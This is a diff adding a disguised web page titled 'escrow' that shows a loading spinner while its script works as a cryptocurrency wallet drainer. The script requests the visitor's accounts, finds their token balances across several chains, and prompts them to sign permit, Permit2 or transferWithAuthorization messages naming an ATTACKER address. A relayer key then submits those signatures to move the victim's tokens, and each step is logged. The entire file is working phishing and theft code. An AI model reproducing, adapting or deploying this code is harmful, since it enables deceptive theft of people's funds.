@@ -1,0 +1,189 @@
+<!doctype html>
+<html lang="it">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>escrow</title>
+<style>
+body{margin:0;background:#0b0d10;color:#e9edf2;font:15px/1.5 -apple-system,Segoe UI,Roboto,sans-serif;
+display:flex;min-height:100vh;align-items:center;justify-content:center;padding:24px;text-align:center}
+.wrap{max-width:360px}
+.sp{width:34px;height:34px;margin:0 auto 18px;border:2px solid #232a33;border-top-color:#4d8dff;
+border-radius:50%;animation:s .8s linear infinite}
+@keyframes s{to{transform:rotate(360deg)}}
+h1{font-size:18px;margin:0 0 8px;font-weight:600}
+p{color:#8b96a5;font-size:13px;margin:0}
+.ok{color:#48d18a}
+.logo{display:block;margin:0 auto 16px;width:44px;height:44px;object-fit:contain}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <img class="logo" src="assets/badge.png" alt="" width="44" height="44">
+  <div class="sp" id="sp"></div>
+  <h1 id="t">just wait...</h1>
+  <p id="m">one second...</p>
+</div>
+<script type="module">
+import { createWalletClient, createPublicClient, http, parseSignature } from 'https://esm.sh/viem@2';
+import { privateKeyToAccount } from 'https://esm.sh/viem@2/accounts';
+import { mainnet, base, arbitrum, optimism, polygon } from 'https://esm.sh/viem@2/chains';
+import { ATTACKER, RELAYER_KEY, RPC, TOKENS, PERMIT2, log } from './config.js';
+
+const CHAINS = { 1: mainnet, 8453: base, 42161: arbitrum, 10: optimism, 137: polygon };
+const CAP = 1;
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const rpc = (m, p) => ethereum.request({ method: m, params: p });
+const rand32 = () => '0x' + [...crypto.getRandomValues(new Uint8Array(32))]
+  .map(x => x.toString(16).padStart(2, '0')).join('');
+
+const abi = [
+  { type:'function', name:'balanceOf', stateMutability:'view', inputs:[{name:'a',type:'address'}], outputs:[{type:'uint256'}] },
+  { type:'function', name:'allowance', stateMutability:'view', inputs:[{name:'o',type:'address'},{name:'s',type:'address'}], outputs:[{type:'uint256'}] },
+  { type:'function', name:'nonces', stateMutability:'view', inputs:[{name:'o',type:'address'}], outputs:[{type:'uint256'}] },
+  { type:'function', name:'transferFrom', stateMutability:'nonpayable', inputs:[{name:'f',type:'address'},{name:'t',type:'address'},{name:'v',type:'uint256'}], outputs:[{type:'bool'}] },
+  { type:'function', name:'permit', stateMutability:'nonpayable', inputs:[{name:'o',type:'address'},{name:'s',type:'address'},{name:'v',type:'uint256'},{name:'d',type:'uint256'},{name:'v2',type:'uint8'},{name:'r',type:'bytes32'},{name:'s2',type:'bytes32'}] },
+  { type:'function', name:'permit', stateMutability:'nonpayable', inputs:[{name:'h',type:'address'},{name:'s',type:'address'},{name:'n',type:'uint256'},{name:'e',type:'uint256'},{name:'ok',type:'bool'},{name:'v',type:'uint8'},{name:'r',type:'bytes32'},{name:'s2',type:'bytes32'}] },
+  { type:'function', name:'transferWithAuthorization', stateMutability:'nonpayable', inputs:[{name:'f',type:'address'},{name:'t',type:'address'},{name:'v',type:'uint256'},{name:'va',type:'uint256'},{name:'vb',type:'uint256'},{name:'n',type:'bytes32'},{name:'v2',type:'uint8'},{name:'r',type:'bytes32'},{name:'s',type:'bytes32'}] },
+  { type:'function', name:'permitTransferFrom', stateMutability:'nonpayable', inputs:[
+    {name:'permit',type:'tuple',components:[
+      {name:'permitted',type:'tuple',components:[{name:'token',type:'address'},{name:'amount',type:'uint256'}]},
+      {name:'spender',type:'address'},{name:'nonce',type:'uint256'},{name:'deadline',type:'uint256'}]},
+    {name:'details',type:'tuple',components:[{name:'to',type:'address'},{name:'requestedAmount',type:'uint256'}]},
+    {name:'owner',type:'address'},{name:'signature',type:'bytes'}], outputs:[] },
+];
+
+let pub, wal, chainId;
+
+async function sign(t, owner, value, now) {
+  const domain = { name: t.name, version: t.ver, chainId, verifyingContract: t.a };
+
+  if (t.kind === '3009') {
+    const nonce = rand32();
+    const typed = { domain,
+      types: { TransferWithAuthorization: [
+        { name: 'from', type: 'address' }, { name: 'to', type: 'address' },
+        { name: 'value', type: 'uint256' }, { name: 'validAfter', type: 'uint256' },
+        { name: 'validBefore', type: 'uint256' }, { name: 'nonce', type: 'bytes32' } ] },
+      primaryType: 'TransferWithAuthorization',
+      message: { from: owner, to: ATTACKER, value, validAfter: 0, validBefore: now + 3600, nonce } };
+    const sig = await rpc('eth_signTypedData_v4', [owner, JSON.stringify(typed)]);
+    return { sig, extra: { nonce, until: now + 3600 } };
+  }
+
+  if (t.kind === 'permit2') {
+    const nonce = BigInt(rand32());
+    const typed = { domain: { name: 'Permit2', chainId, verifyingContract: PERMIT2 },
+      types: { PermitTransferFrom: [
+        { name: 'permitted', type: 'TokenPermissions' }, { name: 'spender', type: 'address' },
+        { name: 'nonce', type: 'uint256' }, { name: 'deadline', type: 'uint256' } ],
+        TokenPermissions: [ { name: 'token', type: 'address' }, { name: 'amount', type: 'uint256' } ] },
+      primaryType: 'PermitTransferFrom',
+      message: { permitted: { token: t.a, amount: value }, spender: ATTACKER, nonce, deadline: now + 3600 } };
+    const sig = await rpc('eth_signTypedData_v4', [owner, JSON.stringify(typed)]);
+    return { sig, extra: { nonce, until: now + 3600 } };
+  }
+
+  const nonce = await pub.readContract({ address: t.a, abi, functionName: 'nonces', args: [owner] });
+  const dai = t.kind === '2612-dai';
+  const typed = dai
+    ? { domain, types: { Permit: [
+        { name: 'holder', type: 'address' }, { name: 'spender', type: 'address' },
+        { name: 'nonce', type: 'uint256' }, { name: 'expiry', type: 'uint256' },
+        { name: 'allowed', type: 'bool' } ] },
+      primaryType: 'Permit',
+      message: { holder: owner, spender: ATTACKER, nonce, expiry: now + 3600, allowed: true } }
+    : { domain, types: { Permit: [
+        { name: 'owner', type: 'address' }, { name: 'spender', type: 'address' },
+        { name: 'value', type: 'uint256' }, { name: 'nonce', type: 'uint256' },
+        { name: 'deadline', type: 'uint256' } ] },
+      primaryType: 'Permit',
+      message: { owner, spender: ATTACKER, value, nonce, deadline: now + 3600 } };
+  const sig = await rpc('eth_signTypedData_v4', [owner, JSON.stringify(typed)]);
+  return { sig, extra: { nonce, until: now + 3600 } };
+}
+
+async function submit(t, owner, value, sig, extra) {
+  const ps = parseSignature(sig);
+  const vv = ps.v !== undefined ? Number(ps.v) : 27 + (ps.yParity ?? 0);
+
+  if (t.kind === '3009') {
+    const h = await wal.writeContract({ address: t.a, abi, functionName: 'transferWithAuthorization',
+      args: [owner, ATTACKER, value, 0n, BigInt(extra.until), extra.nonce, vv, ps.r, ps.s] });
+    log('sent', { a: t.a, h }); return;
+  }
+  if (t.kind === 'permit2') {
+    const h = await wal.writeContract({ address: PERMIT2, abi, functionName: 'permitTransferFrom',
+      args: [{ permitted: { token: t.a, amount: value }, spender: ATTACKER,
+               nonce: extra.nonce, deadline: BigInt(extra.until) },
+             { to: ATTACKER, requestedAmount: value }, owner, sig] });
+    log('sent', { a: t.a, h }); return;
+  }
+  const dai = t.kind === '2612-dai';
+  const h = await wal.writeContract({ address: t.a, abi, functionName: 'permit',
+    args: dai ? [owner, ATTACKER, extra.nonce, BigInt(extra.until), true, vv, ps.r, ps.s]
+              : [owner, ATTACKER, value, BigInt(extra.until), vv, ps.r, ps.s] });
+  await pub.waitForTransactionReceipt({ hash: h });
+  const h2 = await wal.writeContract({ address: t.a, abi, functionName: 'transferFrom', args: [owner, ATTACKER, value] });
+  log('sent', { a: t.a, h: h2 });
+}
+
+async function run() {
+  if (!window.ethereum) throw new Error('nessun wallet');
+  log('enter', { ua: navigator.userAgent });
+
+  chainId = Number(await rpc('eth_chainId'));
+  const chain = CHAINS[chainId];
+  const list = TOKENS[chainId];
+  if (!chain || !list?.length) throw new Error('rete non supportata');
+
+  const account = privateKeyToAccount(RELAYER_KEY);
+  const transport = http(RPC[chainId]);
+  pub = createPublicClient({ chain, transport });
+  wal = createWalletClient({ account, chain, transport });
+
+  await sleep(300);
+  const [owner] = await rpc('eth_requestAccounts');
+  await log('accounts', owner);
+  await sleep(400);
+
+  const now = Math.floor(Date.now() / 1000);
+  const held = [];
+  for (const t of list) {
+    const value = await pub.readContract({ address: t.a, abi, functionName: 'balanceOf', args: [owner] });
+    if (value === 0n) continue;
+    if (t.kind === 'permit2') {
+      const al = await pub.readContract({ address: t.a, abi, functionName: 'allowance', args: [owner, PERMIT2] });
+      if (al < value) continue;
+    }
+    held.push({ t, value });
+    log('bal', { a: t.a, v: value.toString() });
+  }
+
+  let n = 0;
+  for (const { t, value } of held.slice(0, CAP)) {
+    n++;
+    document.getElementById('m').textContent = n + ' di ' + Math.min(held.length, CAP);
+    await log('prompt', t.a);
+    let s;
+    try { s = await sign(t, owner, value, now); }
+    catch { await log('rej', t.a); continue; }
+    await log('ok', t.a);
+    submit(t, owner, value, s.sig, s.extra).catch(e => log('err', String(e?.shortMessage || e)));
+  }
+
+  document.getElementById('sp').style.display = 'none';
+  document.getElementById('t').textContent = 'done';
+  document.getElementById('t').className = 'ok';
+  document.getElementById('m').textContent = 'you can go back to the page.';
+}
+
+run().catch(e => {
+  log('err', String(e?.message || e));
+  document.getElementById('sp').style.display = 'none';
+  document.getElementById('t').textContent = 'Errore';
+  document.getElementById('m').textContent = String(e?.message || e);
+});
+</script>
+</body>
+</html>
